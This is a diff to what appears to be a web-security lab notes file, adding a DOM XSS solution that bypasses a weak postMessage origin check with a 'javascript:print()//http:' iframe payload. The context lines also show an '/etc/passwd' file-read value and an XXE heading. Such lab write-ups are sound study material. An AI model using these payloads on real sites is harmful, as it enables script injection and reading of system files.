@@ -73,6 +73,17 @@ filename=/etc/passwd
 
 ---
 
+### DOM XSS using web messages and a JavaScript URL
+
+**Methodology:** The web message listener does a weak `indexOf()` check for `"http:"`/`"https:"` anywhere in the message, then sends it to a `location.href` sink. Send a `javascript:` URL that satisfies the check by appending `//http:` as a comment.
+
+**Payload(s):**
+```
+<iframe src="https://YOUR-LAB-ID.web-security-academy.net/" onload="this.contentWindow.postMessage('javascript:print()//http:','*')">
+```
+
+---
+
 ## XXE injection
 
 ### Blind XXE with out-of-band interaction via XML parameter entities
